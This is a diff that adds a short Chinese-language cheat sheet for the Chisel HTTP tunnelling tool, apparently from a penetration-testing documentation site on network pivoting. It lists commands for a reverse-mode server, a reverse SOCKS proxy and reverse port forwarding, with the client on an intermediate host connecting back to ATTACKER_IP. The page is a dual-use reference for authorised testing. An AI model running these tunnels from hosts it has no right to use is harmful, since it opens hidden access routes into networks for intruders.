@@ -1,0 +1,32 @@
+---
+title: Chisel
+description: 基于 HTTP 的 TCP/UDP 隧道工具常用命令。
+---
+
+## 启动服务端
+
+```bash
+chisel server --reverse -p 8000
+```
+
+## 建立反向 SOCKS
+
+在中间主机运行客户端：
+
+```bash
+chisel client ATTACKER_IP:8000 R:socks
+```
+
+## 反向端口转发
+
+```bash
+chisel client ATTACKER_IP:8000 R:LOCAL_PORT:TARGET:TARGET_PORT
+```
+
+## 使用注意
+
+确认监听地址、连接方向、目标端口和回程路径。具体功能和参数以当前 Chisel 版本的官方文档为准。
+
+## 关联专题
+
+[Pivoting 与网络隧道](/docs/internal-network/pivoting/overview) · [端口转发与代理](/docs/internal-network/port-forwarding)
